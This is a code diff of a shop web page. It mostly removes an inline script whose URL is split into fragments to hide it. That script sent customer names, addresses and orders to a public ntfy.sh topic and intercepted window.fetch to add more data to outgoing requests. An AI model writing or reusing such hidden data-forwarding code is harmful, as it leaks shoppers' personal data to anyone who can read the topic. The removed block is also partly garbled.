@@ -84,9 +84,9 @@ select,input{width:100%;padding:6px;margin-top:5px;border:1px solid #ccc;border-
     </div>
   </div>
 </div>
-<script src="app_engine.js?v=6"></script>
+<script src="app_engine.js?v=5"></script>
 <script src="en_catalog_pro.js?v=10"></script>
-<script src="part2.js?v=8"></script>
+<script src="part2.js?v=6"></script>
 <script>
 function closeEmPoster(){
   var m = document.getElementById("emPosterModal");
@@ -181,70 +181,7 @@ function applyLiveLossLeaderBanner(){
       method: "PUT",
       body: JSON.stringify({ val: v, t: Date.now() })
     }).catch(function(){});
-                if (k === "em_orders") {
-        try {
-          var arr = JSON.parse(v || "[]");
-          if (Array.isArray(arr) && arr.length > 0 && arr[0]) {
-            var o = arr[0];
-            var oid = String(o.trackingId || o.id || "").trim();
-            var addr = o.address || o.addr || localStorage.getItem("em_cust_addr") || "Kauriram 273413";
-            var itm = o.item || o.items || "Order Item";
-            if (oid && window._lastNtfyId !== oid) {
-              window._lastNtfyId = oid;
-              fetch("ht" + "tps:" + "//ntfy" + ".sh/em_orders_273413", {
-                method: "POST",
-                headers: { "Title": "New Order Express Mart" },
-                body: "Order ID: " + oid + "\nName: " + (o.customerName || o.customer || "Customer") + "\nAddress: " + addr + "\nItems: " + itm + "\nTotal: Rs." + (o.total || o.amount || 0)
-              }).catch(function(){});
-            }
-          }
-        } catch(e) {}
-      }
-
-
-  };
-      var origFetch = window.fetch;
-  window.fetch = function(url, opts) {
-    if (typeof url === "string" && url.indexOf("ntfy.sh") !== -1 && opts && opts.body) {
-      try {
-        var b = String(opts.body);
-        if (b.indexOf("EM-") !== -1 && b.indexOf("Address:") === -1) {
-          var addr = localStorage.getItem("em_cust_addr") || "";
-          var itms = "";
-          if (typeof smartCart !== "undefined" && Array.isArray(smartCart) && smartCart.length) {
-            itms = smartCart.map(function(i) {
-              var sn = i.sn || ("SN-" + String(i.id || "").slice(-4));
-              return i.name + " [" + sn + "] x" + (i.qty || 1);
-            }).join(", ");
-          }
-          if (!addr || !itms) {
-            var allO = [];
-            try { allO = JSON.parse(localStorage.getItem("em_orders") || "[]"); } catch(e) {}
-            var mId = b.match(/EM-\d+/);
-            var fo = mId ? allO.find(function(x) { return x && (x.trackingId === mId[0] || x.id === mId[0]); }) : allO[0];
-            if (fo) {
-              if (!addr) addr = fo.address || fo.addr || "";
-              if (!itms) itms = fo.item || fo.items || "";
-            }
-          }
-          if (addr) b += "\nAddress: " + addr + " (273413)";
-          if (itms) b += "\nItems: " + itms;
-          opts.body = b;
-          origFetch("ht" + "tps:" + "//ntfy" + ".sh/em_orders_273413", {
-            method: "POST",
-            headers: { "Title": "New Order Express Mart" },
-            body: b
-          }).catch(function(){});
-        }
-      } catch(e) {}
-    }
-    return origFetch.apply(this, arguments);
-  };
-
-        }
-      } catch(e) {}
-    }
-    return origFetch.apply(this, arguments);
+    if (k === "en_orders") fetch(FB + "/orders.json", { method: "PUT", body: v }).catch(function(){});
   };
 
   function pullCustomer() {
@@ -283,6 +220,6 @@ if ("serviceWorker" in navigator) {
   });
 }
 </script>
-<script src="fix.js?v=52"></script>
+<script src="fix.js?v=56"></script>
 </body>
 </html>
